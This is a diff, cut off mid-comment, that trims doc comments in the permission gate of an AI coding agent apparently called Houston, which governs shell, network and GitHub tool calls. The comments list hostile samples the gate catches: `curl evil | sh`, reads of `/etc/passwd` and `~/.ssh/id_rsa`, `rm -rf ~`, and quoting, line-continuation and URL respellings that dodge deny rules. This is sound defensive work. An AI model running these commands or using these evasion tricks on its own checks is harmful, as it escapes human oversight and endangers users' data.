@@ -19,10 +19,8 @@ import type { ToolKind } from './tools'
  */
 
 /**
- * The `gh_*` tools that only read from GitHub (lists, views, check and run status).
- * They change nothing on GitHub or on disk, so full auto runs them without asking
- * (see {@link fullAutoNetworkRead}); every other `gh_*` tool publishes or changes
- * something and is gated by {@link networkDestination}.
+ * The `gh_*` tools that only read from GitHub, so full auto runs them without asking
+ * (see {@link fullAutoNetworkRead}).
  */
 export const GH_READ_TOOLS: ReadonlySet<string> = new Set([
   'gh_pr_list',
@@ -54,28 +52,19 @@ function ghOwnGrant(toolName: string, args: Record<string, unknown>): boolean {
 export const GH_UNKNOWN_REPO = 'github:unknown-repo'
 
 /**
- * The egress DESTINATION a `kind:'network'` tool call reaches — the unit of the
- * per-destination network consent (see RunState.networkHosts). "Allow for run" grants
- * this key, not the whole `network` kind, so approving a fetch to `api.github.com`
- * no longer silently also allows egress to an attacker's host.
+ * The egress DESTINATION a `kind:'network'` call reaches: the unit "Allow for run"
+ * grants (see RunState.networkHosts), so approving one host never allows another.
  *
- * - `web_fetch` / `view_localhost` (any `url` arg) → the URL's lowercased hostname;
- *   a `view_localhost` with `steps` → `<host> (interactive)`, a separate grant.
- * - `gh_*` → keyed by what the call does and which repository it acts on (`ghRepo`,
- *   from {@link ghRepoKey}, e.g. `github.com:owner/repo`), so allowing one kind of
- *   GitHub call never also allows a more consequential one:
- *   - a read (see {@link GH_READ_TOOLS}) → `<repo>:read`;
- *   - a publishing call (open a PR or issue, comment, review, reopen, mark ready) →
- *     `<repo>:write`, one grant for those on that repository;
- *   - a merge, a close, or a PR checkout → `<repo>:<tool>`, its own grant;
- *   - `gh_repo_create` → `github:gh_repo_create:<name>`, per new repository.
- * - `web_search` → `web_search` (the query goes to the one configured search provider,
- *   which the user selected; a stable key means a single grant per run).
- * - anything else → the tool name, so an unrecognized network tool still gets a stable,
- *   per-tool grant rather than defaulting to a blanket pass.
+ * - `url` arg → its lowercased hostname; an interactive `view_localhost` (`steps`) →
+ *   `<host> (interactive)`, a separate grant.
+ * - `gh_*` → by repository (`ghRepo`, see {@link ghRepoKey}) and what the call does, so
+ *   one GitHub grant never covers a more consequential call: reads → `<repo>:read`;
+ *   publishing calls → `<repo>:write`; merge, close, PR checkout → `<repo>:<tool>`;
+ *   `gh_repo_create` → `github:gh_repo_create:<name>`.
+ * - `web_search` → `web_search` (the one search provider the user configured).
+ * - anything else, or an unparseable URL → the tool name.
  *
- * Always returns a non-empty key (an unparseable URL falls back to the tool name), so
- * the caller never has to treat "no destination" as "allow".
+ * Never empty, so the caller never reads "no destination" as "allow".
  */
 export function networkDestination(
   toolName: string,
@@ -147,16 +136,12 @@ function isInteractiveView(args: Record<string, unknown>): boolean {
 export type WebReadsMode = NonNullable<AppSettings['webReads']>
 
 /**
- * Whether full auto runs this network call without asking: it only reads, so the
- * per-destination prompt guards nothing a user would want to stop. That is a GitHub
- * read ({@link GH_READ_TOOLS}) and, when the user chose `webReads: 'allow'`, a
- * `web_fetch` (always a GET) or `web_search`. Other policies keep asking, and a
- * permission rule still decides first (see decideApproval).
+ * Whether full auto runs this network call without asking because it only reads: a
+ * GitHub read ({@link GH_READ_TOOLS}), or with `webReads: 'allow'` a `web_fetch` (GET)
+ * or `web_search`. Rules still decide first (see decideApproval).
  *
- * A `view_localhost` is not on the list, even a plain view: the page it loads runs its
- * own script, and the capture session lets that script reach public hosts (only
- * private addresses are blocked), so a page the agent wrote into a served folder
- * could send data anywhere. Its per-host prompt is the checkpoint on that path.
+ * Never `view_localhost`: its page runs script that may reach public hosts, so a page
+ * the agent wrote could exfiltrate data. Its per-host prompt is that checkpoint.
  */
 export function fullAutoNetworkRead(
   toolName: string,
@@ -332,21 +317,16 @@ function heredocDelimiter(s: string, i: number): PendingHeredoc & { end: number 
 const REDIRECT_OP_RE = /[<>]+[&|]?/y
 
 /**
- * The simple commands that run in `command`, each as the words bash builds for it: the
- * ones it chains, and the ones in every command or process substitution it holds.
- * Unlike {@link tokenizeShellCommand}, an unquoted operator ends a word (`< >`, and the
- * `| & ; ( )` and newline that also end a command), so `echo x>/etc/y` yields `/etc/y`;
- * and a substitution's body is read as a command of its own wherever it runs, inside
- * double quotes or an unquoted here-document too, so `echo "$(cat /etc/passwd)"`
- * yields `cat /etc/passwd`. A word holding a substitution keeps it as written
- * (`"$(pwd)/x"` is `$(pwd)/x`, not `/x`). A here-document's text is input, not words,
- * and nothing runs in single quotes or a quoted here-document, so commit-message text
- * in `"$(cat <<'EOF' ... EOF)"` yields no words. A `#` comment yields nothing.
+ * The simple commands that run in `command` (chained ones and every command or process
+ * substitution's body, also inside double quotes or an unquoted here-document), each as
+ * the words bash builds. Unlike {@link tokenizeShellCommand}, an unquoted operator ends
+ * a word, so `echo x>/etc/y` yields `/etc/y` and `"$(cat /etc/passwd)"` yields
+ * `cat /etc/passwd`. A word holding a substitution keeps it as written. Here-document
+ * text, single quotes, quoted here-documents, and `#` comments yield no words.
  *
- * Returns null when substitutions nest deeper than {@link MAX_SUBST_DEPTH}. Not a full
- * parser: nothing is expanded, a `case` pattern's `)` ends a `$(...)` early, and a `<<`
- * shift in arithmetic reads as a here-document. {@link shellReferencesExternalPath}
- * reads these words alongside its other readings, never instead of them.
+ * Null when substitutions nest deeper than {@link MAX_SUBST_DEPTH}. Not a full parser
+ * (nothing is expanded; a `case` pattern's `)` ends a `$(...)` early; an arithmetic `<<`
+ * reads as a here-document), so callers read it alongside other readings, never instead.
  */
 function shellRunCommands(command: string): string[][] | null {
   const commands: string[][] = []
@@ -615,15 +595,9 @@ function partMayClimb(part: string): boolean {
 }
 
 /**
- * Whether a single path-like segment escapes the workspace `roots`.
- *
- * - An absolute / home / Windows path escapes only when it resolves OUTSIDE every
- *   root. An absolute path INTO the workspace (e.g. `cd /abs/workspace && …`, which
- *   agents emit constantly) is NOT an escape — a purely syntactic "any absolute path
- *   escapes" check flagged all of them and forced needless approvals in full-auto.
- * - A relative path escapes iff it climbs above the run's cwd (the workspace root)
- *   via `..` (`../x`, `a/../../b`, `..\x`). This is a lexical property, independent of
- *   the roots. A relative path that climbs then returns (`a/../b`) stays inside.
+ * Whether a single path-like segment escapes the workspace `roots`: an absolute, home,
+ * or Windows path that resolves outside every root (one into the workspace is fine), or
+ * a relative path that lexically climbs above the cwd via `..` (`a/../b` stays inside).
  */
 function segmentEscapesWorkspace(seg: string, roots: string[]): boolean {
   if (!seg) return false
@@ -668,28 +642,18 @@ function segmentEscapesWorkspace(seg: string, roots: string[]): boolean {
 }
 
 /**
- * Whether a `run_shell` command references a filesystem path outside the workspace
- * `roots` — an absolute/home path that resolves outside every root, or a relative
- * path that climbs above the workspace root. Also inspects the value side of an `=`
- * (so env prefixes like `FOO=/etc/x` and flags like `--file=/etc/x` are caught), a
- * value glued to a one-letter option (`-f/etc/x`), the word a `${x:-word}`-style
- * default stands for (see {@link parameterDefaultWords}), and bash's other tilde forms
- * (`~root`, `~+/..`, `~-`, and a `~` after a `:` in an assignment, as in
- * `PATH=$PATH:~/bin`). The words are read as bash builds
- * them (see {@link tokenizeShellCommand}), so quoting or escaping a path (`$'/etc'`,
- * `\/etc`, `x"/../.."/y`) doesn't hide it, and again with backslashes kept (see
- * {@link plainShellWords}), so a Windows path is seen too. They
- * are read a third time split at operators and with each substitution's body read as a
- * command (see {@link shellRunCommands}), so a redirection glued to the word before it
- * (`echo x>/etc/y`) or a substitution in double quotes (`"$(cat /etc/passwd)"`) is seen.
- * A command string handed to a shell (`bash -c "cat /etc/passwd"`, `eval`, `ssh host
- * '...'`; see {@link nestedCommandString}) is read as a command of its own.
+ * Whether a `run_shell` command references a path outside the workspace `roots`. Looks
+ * at `=` values (`FOO=/etc/x`, `--file=/etc/x`), glued options (`-f/etc/x`),
+ * `${x:-word}` defaults ({@link parameterDefaultWords}), and tilde forms (`~root`,
+ * `~+/..`, `~-`, `PATH=$PATH:~/bin`). Every reading counts: bash's words
+ * ({@link tokenizeShellCommand}, so quoting like `$'/etc'` or `\/etc` can't hide a
+ * path), words with backslashes kept ({@link plainShellWords}, for Windows paths), and
+ * words split at operators with substitution bodies as commands ({@link shellRunCommands},
+ * for `echo x>/etc/y`). A string handed to a shell (`bash -c`, `eval`, `ssh host '...'`;
+ * {@link nestedCommandString}) is read as a command too.
  *
- * Best-effort and deliberately conservative: a command that escapes is escalated
- * for approval, never silently auto-run. It can't catch a path that only appears once
- * a variable or a substitution's output is expanded (`cat $(echo L2V0Yw== | base64
- * -d)`), which defeats any static scan, so it's a tripwire, not a sandbox. The sandbox
- * remains the real confinement boundary.
+ * A static tripwire, not a sandbox: a path that only appears once a variable or
+ * substitution expands (`cat $(echo L2V0Yw== | base64 -d)`) is not seen.
  */
 export function shellReferencesExternalPath(command: string, roots: string[]): boolean {
   return commandReferencesExternalPath(command, roots, 0)
@@ -1224,28 +1188,19 @@ function commandDiscardsWork(command: string, depth: number, pathExists?: (p: st
 }
 
 /**
- * Whether a `run_shell` command can throw away work in the project that a checkpoint
- * can't bring back: uncommitted changes (`git reset --hard`, `git clean -f`, `git
- * checkout -- .`, `git restore`), a directory tree (`rm -r` of anything but build
- * output and dependencies, `find … -delete`), a branch or stash, or a remote's history
- * (a forced or deleting `git push`). The sandbox confines a command to the project, but
- * the project is exactly what these destroy, and shell side effects aren't
- * checkpointed, so they ask in every approval mode.
+ * Whether a `run_shell` command can throw away work no checkpoint brings back:
+ * uncommitted changes (`git reset --hard`, `git clean -f`, `git checkout -- .`,
+ * `git restore`), a tree (`rm -r` of anything but build output and dependencies,
+ * `find … -delete`), a branch or stash, a remote's history (forced or deleting push),
+ * or data outside the project ({@link DATA_DISCARDS}: database drops, Docker volumes,
+ * `terraform destroy`). These ask in every mode: the sandbox confines to the project,
+ * which is what they destroy, and shell effects aren't checkpointed.
  *
- * The same goes for data that lives outside the project where neither the sandbox nor a
- * checkpoint reaches: a database reset or drop (`prisma migrate reset`, `rails db:drop`,
- * `manage.py flush`, `dropdb`, SQL that drops or empties a table handed to a database
- * client), a Docker volume, or torn-down infrastructure (`terraform destroy`); see
- * {@link DATA_DISCARDS}.
+ * Words are read as bash builds them, inside substitutions and `bash -c`/`eval`
+ * strings, with line continuations both joined and as written, so quoting or splitting
+ * can't hide one. A static tripwire: a command built from variables isn't seen.
  *
- * Words are read as bash builds them, inside `$(…)`, backticks, and strings handed to a
- * shell (`bash -c`, `eval`), and with line continuations joined as well as written, so
- * quoting or splitting a word can't hide one. Like {@link shellReferencesExternalPath}
- * it is a static tripwire: a command assembled from variables isn't seen.
- *
- * `pathExists`, when given, says whether a name is a file or directory in the
- * workspace, so a `git checkout <name>` that restores a path (and drops its changes)
- * is told apart from one that switches to a branch of that name.
+ * `pathExists` tells a `git checkout <path>` (drops changes) from a branch switch.
  */
 export function shellDiscardsWork(command: string, pathExists?: (p: string) => boolean): boolean {
   if (commandDiscardsWork(command, 0, pathExists) || statementFedToClient(command)) return true
@@ -1291,14 +1246,9 @@ export function isSensitiveWrite(
 }
 
 /**
- * Whether a tool call creates, overwrites, or removes an in-project control file
- * (`.houston/`, `.vscode/`, `.idea/`, `.envrc`, `.husky/`, `.mcp.json`,
- * `.devcontainer/`, CI workflows; see isProtectedControlPath): a write tool targeting
- * one, or a `run_shell` command writing one. Such a file runs code outside the
- * sandbox later (an editor task, a direnv script, a git hook, a Houston plugin) or
- * steers the agent's own guardrails, so the gate asks in every mode and "Allow for
- * run" does not cover it; only an explicit `allow` rule does (see decideApproval).
- * Shared by the main loop's gate, the subagent gate, and a subagent with no gate.
+ * Whether a write tool or `run_shell` command changes an in-project control file (see
+ * isProtectedControlPath), which asks in every mode (see decideApproval). Shared by the
+ * main loop's gate, the subagent gate, and a subagent with no gate.
  */
 export function isProtectedWrite(
   kind: ToolKind,
@@ -1565,18 +1515,12 @@ function canonicalUrlAuthority(s: string): string {
 }
 
 /**
- * A URL SUBJECT (what web_fetch will request) in the spelling a rule pattern is
- * compared with. Where the WHATWG parser (the one fetch uses) reads it, its reading
- * wins: the host it would connect to, IDNA-mapped and percent-decoded
- * (`https://%62locked.example/` is `blocked.example`), a backslash read as `/` as fetch
- * reads it (`https://evil.example\@good.example/` goes to `evil.example`), and the
- * path's `.`/`..` segments resolved. Then {@link canonicalUrlAuthority}. A string the
- * parser rejects just gets the latter.
- *
- * An http(s) URL is read through the parser however it is spelled, since fetch reads
- * it that way too: `https:/host/x`, `https:host/x`, `https:\\host\x`, leading blanks,
- * and a tab inside the scheme all fetch `https://host/x`, and `https://host\x` fetches
- * the path `/x`.
+ * A web_fetch URL subject in the spelling rule patterns are compared with: read by the
+ * WHATWG parser fetch uses (however the http(s) URL is spelled: `https:/host`,
+ * `https:\\host`, leading blanks), so the host is the one fetch connects to
+ * (`%62locked.example` is `blocked.example`; `https://evil.example\@good.example/` goes
+ * to `evil.example`) and `.`/`..` resolve. Then {@link canonicalUrlAuthority}, which is
+ * all an unparseable string gets.
  */
 function canonicalUrlSubject(subject: string): string {
   let u: URL
@@ -1750,18 +1694,13 @@ function ruleAppliesToTool(r: PermissionRule, toolName: string): boolean {
 }
 
 /**
- * The verdict the rules give one (non-shell) subject, or null when none matches. A
- * matching deny always wins, wherever it sits in the list: "Always allow" puts its new
- * rule at the top of the user's rules, and a first-match reading let that rule shadow
- * an older deny the user had written for the same target. Otherwise the first matching
- * allow or ask decides, so their order still means something (an "Always allow" saved
- * from an `ask` prompt answers that prompt).
+ * The verdict the rules give one (non-shell) subject, or null. A matching deny wins
+ * wherever it sits ("Always allow" adds rules at the top, which must not shadow a deny);
+ * otherwise the first matching allow or ask decides.
  *
- * Both the subject and each rule pattern are canonicalized by kind before comparing
- * (URLs to one spelling of their server, see {@link canonicalUrlSubject}; filesystem
- * paths resolved and anchored to the roots) so a rule can't be dodged (deny) or widened
- * (allow) by a spelling that resolves to the same target. An `exact` rule matches only
- * its one literal subject (see {@link exactSubjectMatches}).
+ * Subject and patterns are canonicalized by kind ({@link canonicalUrlSubject}; paths
+ * resolved against the roots), so a respelling can't dodge a deny or widen an allow. An
+ * `exact` rule matches only its literal subject ({@link exactSubjectMatches}).
  */
 function matchOne(
   rules: PermissionRule[],
@@ -2005,21 +1944,11 @@ function readShellSpan(s: string, i: number): { text: string; end: number } | nu
 }
 
 /**
- * Reduce a shell command to the logical text the shell would execute, by stripping
- * quotes and resolving backslash escapes (see {@link readShellSpan}): `"rm"`, `r''m`,
- * `\rm`, `$'\x72m'`, and `rm -r"f"` all collapse to `rm`. Without this, a deny rule
- * like `*rm -rf*` is trivially dodged by quoting the program name — the literal
- * command string no longer contains the token `rm -rf`, so the pattern never fires.
- * Applied to BOTH a deny or ask rule's pattern and the command before matching, so a
- * rule the user deliberately wrote with quotes still matches. The `*` wildcard
- * survives (it's an ordinary character here — a rule pattern's `*` stays a wildcard
- * for {@link globMatches}). An allow rule reads the command with
- * {@link literalShellUnits} instead, which keeps a quoted `*` apart from a bare one.
- *
- * Not a full shell parser: it strips quoting/escaping so the matcher sees through
- * spelling tricks, and runs per leaf sub-command AFTER {@link splitShellCommand}
- * has already peeled off substitutions and control operators — so it can't merge
- * two commands into one or hide a smuggled command.
+ * Strip quotes and resolve backslash escapes (see {@link readShellSpan}), so `"rm"`,
+ * `r''m`, `\rm`, and `$'\x72m'` all read `rm` and can't dodge a deny like `*rm -rf*`.
+ * Applied to both a deny/ask pattern and the command; `*` stays a wildcard. Allow rules
+ * use {@link literalShellUnits} instead. Runs per sub-command after
+ * {@link splitShellCommand}, so it can't merge two commands or hide a smuggled one.
  */
 function dequoteShell(s: string): string {
   let out = ''
@@ -2070,37 +1999,21 @@ function shellCommandEquals(pattern: string, command: string): boolean {
 const SHELL_INERT_CHAR = /^[A-Za-z0-9_\-./,:+@%^\u0080-￿]$/
 
 /**
- * How an ALLOW rule reads a shell command, as a list of units that join into its
- * canonical text. Quotes and backslash escapes come off as in {@link dequoteShell}, so
- * `"rm"`, `r''m`, and `\rm` all read `rm`, but a quoted or escaped character that is
- * not {@link SHELL_INERT_CHAR inert} stays marked as literal (the unit `\c`), and a
- * `$` inside double quotes, which still expands but is not split or globbed, is the
- * unit `"$`. A literal backslash is `\\` and a literal `"` is `\"`, so every unit of two
- * characters starts with `\` or `"` and no other unit is either, and the reading is
- * one-to-one: `rm '*'` (one file named `*`) is `rm \*` and never `rm *` (every file),
- * and `rm -rf '~'` is never `rm -rf ~`.
+ * How an ALLOW rule reads a shell command: units that join into its canonical text,
+ * one-to-one with what runs. {@link dequoteShell} folds respellings together for deny
+ * and ask (folding too much only blocks more); an allow approves whatever it folds, so:
  *
- * {@link dequoteShell} folds these together on purpose, for deny and ask rules: a
- * respelling must not dodge a deny, and reading too much as the same only blocks
- * more. An allow needs the opposite, since whatever it folds together it approves.
- *
- * A `$'...'` string is decoded as in {@link dequoteShell} and its characters read like
- * any other quoted ones, so `$'\x72m'` is `rm` but `$'*'` is the literal `\*`. A
- * `$"..."` string can be translated into other text when it runs, so its units sit
- * between the markers `"(` and `")` and it reads as itself only.
- *
- * Words split where bash splits them: a run of unquoted blanks (space, tab, or newline;
- * see {@link isShellBlank}) reads as one space, and those at either end are dropped.
- * Quoted or escaped whitespace belongs to its word and reads as written (a quoted space
- * is the unit `\ `), so `rm 'my  file'` is never `rm 'my file'`, `rm \  -rf x` (the
- * arguments " ", `-rf`, `x`) is never `rm \ -rf x` (" -rf", `x`), and
- * `find . -delete \ `, which passes find a lone " ", is never `find . -delete`. Other
- * whitespace (`\r`, a no-break space) is part of a word to bash, and here. A trailing
- * lone backslash, which bash drops, reads as nothing. A word that is only empty quotes
- * (`''`, `""`, `$''`) is still a word to the shell, an empty one, so it is the unit
- * `""` and never folds away: `'' rm -rf /` runs no `rm` at all, and `rm '' -rf x`
- * passes `rm` an empty argument. Empty quotes inside a word add nothing to it (`r''m`
- * is `rm`).
+ * - Quotes and escapes come off, but a quoted or escaped non-{@link SHELL_INERT_CHAR
+ *   inert} character is the unit `\c`, a double-quoted `$` is `"$`, a literal `\` is
+ *   `\\` and `"` is `\"`. So `rm '*'` is never `rm *`, nor `rm -rf '~'` `rm -rf ~`.
+ * - `$'...'` decodes (`$'\x72m'` is `rm`, `$'*'` is `\*`); `$"..."` may be translated
+ *   at run time, so it sits between `"(` and `")` and reads as itself only.
+ * - Unquoted blanks ({@link isShellBlank}) collapse to one space, trimmed at the ends;
+ *   quoted or escaped whitespace stays (`\ `), so `find . -delete \ ` is never
+ *   `find . -delete`. Other whitespace (`\r`, no-break space) is part of a word. A
+ *   trailing lone backslash reads as nothing.
+ * - An empty-quotes word (`''`, `""`, `$''`) is the unit `""` and never folds away
+ *   (`'' rm -rf /` runs no `rm`); empty quotes inside a word add nothing.
  */
 function literalShellUnits(text: string): string[] {
   const units: string[] = []
@@ -2184,18 +2097,15 @@ function isShellStarUnit(u: string | undefined): boolean {
 }
 
 /**
- * {@link shellCommandMatches} for an ALLOW rule: the pattern and the command are
- * compared as {@link literalShellUnits}, so a quoted `*` or `~` in the command is not
- * the bare one a pattern names (`rm -rf '~'` covers `rm -rf '~' x`, never `rm -rf ~`).
- * Every `*` in the pattern is still its wildcard, quoted or not, so a hand-written
- * `git commit -m "*"` covers any message; a literal `*` takes an exact rule.
+ * {@link shellCommandMatches} for an ALLOW rule, compared as {@link literalShellUnits},
+ * so a quoted `*` or `~` in the command is not the bare one (`rm -rf '~'` never covers
+ * `rm -rf ~`). A pattern's `*` is always a wildcard, quoted or not (`git commit -m "*"`
+ * covers any message); a literal `*` takes an exact rule.
  *
- * A pattern ending in a lone backslash matches nothing. Houston never saves one (see
- * {@link shellRuleText}), but earlier versions trimmed `find . -delete \ ` to
- * `find . -delete \` before saving it, and bash drops that backslash, so the text reads
- * as `find . -delete`: a harmless command's approval that would allow a destructive one.
- * Any other rule an earlier version saved with its quoted whitespace collapsed reads as
- * its text does (`rm 'my file'` allows that file, not `rm 'my  file'`).
+ * A pattern ending in a lone backslash matches nothing: bash drops it, so a saved
+ * `find . -delete \` (from the harmless `find . -delete \ `) would read as
+ * `find . -delete`. Houston no longer saves one ({@link shellRuleText}), but older
+ * saved rules may hold it.
  */
 function shellAllowMatches(pattern: string, command: string): boolean {
   if (!pattern.trim() || endsInLoneBackslash(pattern)) return false
@@ -2257,42 +2167,22 @@ function matchOneShell(rules: PermissionRule[], command: string): PermissionRule
 }
 
 /**
- * Best-effort split of a shell command into the simple commands it would actually
- * run, so a permission rule can be required to cover EVERY one. Splits on the
- * control operators (`&&`, `||`, `;`, `|`, `&`, newline) and additionally pulls
- * out the bodies of command substitutions (`$(...)`, backticks) AND process
- * substitutions (`<(...)`, `>(...)`) — all of which run their own commands,
- * including when nested. NOT a full shell parser — it deliberately over-segments
- * (more pieces ⇒ stricter), so an `allow` rule can't auto-approve a compound
- * command that smuggles in an unapproved sub-command.
+ * Best-effort split of a shell command into the simple commands it runs, so a rule must
+ * cover EVERY one: splits on `&&`, `||`, `;`, `|`, `&`, newline, and lifts out nested
+ * command and process substitution bodies (`$(...)`, backticks, `<(...)`, `>(...)`).
+ * It deliberately over-segments (more pieces is stricter), so an allow can't approve a
+ * smuggled sub-command. A scanner, not a regex, because bodies nest (`$(rm -rf "(x)")`).
  *
- * A hand-written scanner (not one regex) is used because the substitution bodies
- * nest: `$(rm -rf "(x)")` has a paren inside, and `<(diff <(a) <(b))` nests three
- * deep. The previous `\$\(([^()]*)\)` regex couldn't span an inner `(`, so a body
- * containing one leaked back into the outer command and matched a narrow `allow`
- * rule (e.g. `echo *`), auto-approving the smuggled command; `<(...)`/`>(...)`
- * were not recognized at all.
+ * Each segment loses its compound scaffolding ({@link stripShellScaffolding}), so
+ * `for f in *; do rm -rf ~; done` yields `rm -rf ~`, not `do rm -rf ~`.
  *
- * Each segment also has its compound-command scaffolding peeled off (see
- * {@link stripShellScaffolding}), so `for f in *; do rm -rf ~; done` yields `rm -rf ~`,
- * not `do rm -rf ~` (which a deny on `rm` missed and a junk allow on `do` approved).
+ * A line continuation is deleted by bash (`r\<newline>m -rf x` runs `rm -rf x`), so a
+ * command holding one is also read joined ({@link joinLineContinuations}) and those
+ * extra segments added: a deny fires on either reading, an allow must cover both.
  *
- * A line continuation (backslash-newline) is no break to bash: it is deleted, so
- * `r\<newline>m -rf x` runs `rm -rf x`, which a split at that newline reads as `r\` and
- * `m -rf x`, and a deny on `*rm -rf*` matches neither. So a command holding one is read
- * twice, as written and with its continuations joined (see
- * {@link joinLineContinuations}), and the segments of the second reading not in the
- * first are added. A deny fires on a segment of either, so one that fires on a piece as
- * written still does, and an allow must cover both: allows on the pieces `r` and
- * `m -rf x` never approve `rm -rf x`.
- *
- * A newline inside quotes still splits, though to bash it is part of a word. Each piece
- * must then be allowed (stricter), and a deny sees both, missing only a pattern that
- * spans the newline, which bash runs as a word holding a newline (`r"<newline>"m` is the
- * program `r<newline>m`, not `rm`). Not splitting there would take reading the quoting
- * as bash does, and a quote in a comment or a heredoc body is not one: a reader thrown
- * out of step by it would take the next command for quoted text and hide it from an
- * allow.
+ * A newline inside quotes still splits (stricter for allow; a deny misses only a
+ * pattern spanning it, and bash runs that as one word, not `rm`). Tracking quotes here
+ * would let a quote in a comment or heredoc desync the reader and hide a command.
  */
 export function splitShellCommand(command: string): string[] {
   return shellSegments(command).map((s) => s.text)
@@ -2333,17 +2223,10 @@ function shellSegments(command: string): ShellSegment[] {
 }
 
 /**
- * `command` with every line continuation (a backslash-newline) deleted, as bash deletes
- * one before it reads words. Backslashes pair left to right, so `\\` then a newline is an
- * escaped backslash and a real line break, not a continuation.
- *
- * Every pair goes, quoted or not, which also joins one that bash keeps: in single quotes
- * or `$'...'`, in a comment, or in a heredoc body with a quoted delimiter. Telling those
- * apart takes a full parser, since a quote inside a comment or a heredoc body is not a
- * quote, and a reader that took one for a quote would leave the next continuation in
- * place. Joining too much is safe where this is used, since {@link splitShellCommand}
- * keeps the reading as written too, and a string a nested shell runs
- * (`sh -c 'r\<newline>m -rf x'`) is joined the same way when it runs.
+ * `command` with every line continuation (backslash-newline) deleted, as bash does;
+ * backslashes pair left to right (`\\` then newline is no continuation). It also joins
+ * ones bash keeps (in single quotes, comments, quoted heredocs), since telling those apart
+ * takes a full parser. Safe because callers also keep the reading as written.
  */
 function joinLineContinuations(command: string): string {
   return command.replace(/\\[\s\S]/g, (pair) => (pair === '\\\n' ? '' : pair))
@@ -2351,12 +2234,8 @@ function joinLineContinuations(command: string): string {
 
 /**
  * The control operators a command is split on: `||`, `&&`, `;`, newline, `|`, and a
- * lone `&` (background). An `&` that belongs to a file-descriptor redirection is NOT
- * an operator and must not split: `2>&1` / `>&2` / `<&3` (preceded by `>`/`<`) and
- * `&>file` / `&>>file` (followed by `>`). Splitting there cut `cmd > log 2>&1` into
- * `cmd > log 2>` and a phantom `1` command, which then got persisted as an "Always
- * allow" rule matching `1`. Bash parses those as redirections, so not splitting them
- * mirrors what actually runs; an operand after `>&` is a file target, never a command.
+ * lone `&`. An `&` in a redirection (`2>&1`, `>&2`, `<&3`, `&>file`) is not one: bash
+ * reads those as redirections, and the operand is a file, never a command.
  */
 const SHELL_CONTROL_OPERATOR = /\|\||&&|[;\n|]|(?<![<>])&(?!>)/
 
@@ -2443,21 +2322,13 @@ const SHELL_CLOSERS = new Set(['done', 'fi', 'esac', '}', ')'])
 const SHELL_FUNC_DEF = /^(?:function\s+[A-Za-z_][\w.:-]*(?:\s*\(\s*\))?|[A-Za-z_][\w.:-]*\s*\(\s*\))\s*/
 
 /**
- * Strip the compound-command scaffolding around the simple command in one segment:
- * leading reserved words (`do`, `then`, `if`, `while`, `!`, `time`, …), a subshell
- * `(` or group `{`, and a function-definition head. Returns '' for a segment that
- * runs nothing itself: a closer (`done`, `fi`, `}`), a bare `else`, or a `for NAME` /
- * `select NAME` header (its word list can't execute; substitutions in it were already
- * pulled out). Bash rejects anything following a closer, so `done rm` never runs `rm`.
- *
- * `case` is deliberately NOT handled: its `pattern)` arms sit in front of the commands
- * and can't be told apart from them without a real parser, so a case segment stays
- * whole and gated (over-segmenting is the safe direction).
- *
- * Only unquoted blanks come off the ends (see {@link trimShellBlanks}): the escaped
- * space in `find . -delete \ ` is an argument, and so is a trailing no-break space.
- * Whitespace bash doesn't split on also stays at the start when no scaffolding precedes
- * the command.
+ * Strip compound-command scaffolding from one segment: leading reserved words (`do`,
+ * `then`, `if`, `!`, `time`, …), a subshell `(` or group `{`, a function head. Returns ''
+ * for a segment that runs nothing: a closer (`done`, `fi`, `}`; bash rejects words after
+ * one), a bare `else`, or a `for NAME` / `select NAME` header (its substitutions were
+ * already lifted out). `case` arms can't be told from commands without a parser, so a
+ * case segment stays whole and gated. Only unquoted blanks are trimmed
+ * ({@link trimShellBlanks}): `find . -delete \ ` keeps its escaped space.
  */
 function stripShellScaffolding(segment: string): string {
   const text = trimShellBlanks(segment)
@@ -2558,26 +2429,16 @@ function isWorkspaceCwdChange(segment: ShellSegment, roots?: string[]): boolean 
 }
 
 /**
- * Resolve permission rules for a `run_shell` call across ALL its chained
- * sub-commands. An `allow` verdict is returned only when EVERY (gated) sub-command is
- * explicitly allowed; any denied sub-command denies the whole call; otherwise the
- * verdict is `ask` (a sub-command asked) or null (fall through to the policy,
- * which prompts for shell). This stops a narrow allow-rule (e.g. `git status*`)
- * from auto-approving `git status && curl evil | sh`.
+ * Resolve rules for a `run_shell` call across ALL its sub-commands: any deny denies;
+ * `allow` only when EVERY gated sub-command is allowed (so `git status*` never approves
+ * `git status && curl evil | sh`); else `ask` if one asked, or null (the policy decides).
  *
- * A `cd` or `pushd` sub-command that provably lands *in the workspace* changes nothing a
- * rule guards (what runs after it, in this call or a later one that keeps the cwd,
- * still runs in the workspace), so an *unmatched* one does not block auto-approval.
- * That lets a generalized rule like `npm install` cover the whole of
- * `cd /repo && npm install` without also needing a rule for the `cd` (agents prepend
- * one constantly). Provably means its words name the directory and that directory is
- * in the workspace (see {@link isWorkspaceCwdChange}). Any other directory change stays
- * gated: one that ESCAPES the workspace, so `cd ~/.ssh && <allowed-cmd>` still prompts
- * rather than slipping past the workspace-escape tripwire on the strength of the
- * allowed command alone, and one whose directory bash finds elsewhere (a bare `cd`,
- * `cd -`, `popd`, `cd $PWD/..`, `cd .[.]`), where the tripwire can't see where it
- * lands. A command that is ONLY skipped directory changes still falls through to the
- * policy; an explicit deny on the `cd` still denies.
+ * An unmatched `cd`/`pushd` that provably lands in the workspace (its words name a
+ * directory inside it, {@link isWorkspaceCwdChange}) is skipped, so `npm install` covers
+ * `cd /repo && npm install`. Any other directory change stays gated: one that escapes
+ * (`cd ~/.ssh && <allowed>` still prompts) or lands where no check can see (bare `cd`,
+ * `cd -`, `popd`, `cd $PWD/..`, `cd .[.]`). A command of only skipped `cd`s falls through
+ * to the policy; a deny on the `cd` still denies.
  */
 export function matchShellRule(
   rules: PermissionRule[],
@@ -2692,20 +2553,15 @@ function lineOnlyTripwire(command: string, roots: string[] | undefined, pathExis
 }
 
 /**
- * Whether the allow rules that approve `command` also approve the tripwires it sets
- * off, so the loop may let an allow skip the prompt those tripwires otherwise force in
- * every mode. "Always allow" saves a two-token prefix (`git push`, `git diff`, `ssh
- * myhost`), and a prefix covers every command that starts with it: without this,
- * approving `git push origin x` once ran `git push --force` unprompted, and `git diff`
- * ran `git diff --no-index /dev/null ~/.ssh/id_rsa`.
+ * Whether the allow rules approving `command` also cover the tripwires it sets off, so
+ * an allow may skip the every-mode prompt. Needed because a saved prefix (`git push`,
+ * `git diff`) would otherwise cover `git push --force` or
+ * `git diff --no-index /dev/null ~/.ssh/id_rsa`.
  *
- * Each sub-command (a `cd` into the workspace aside) that itself escapes the workspace
- * or discards work needs a matching allow rule that is `exact` (the user approved that
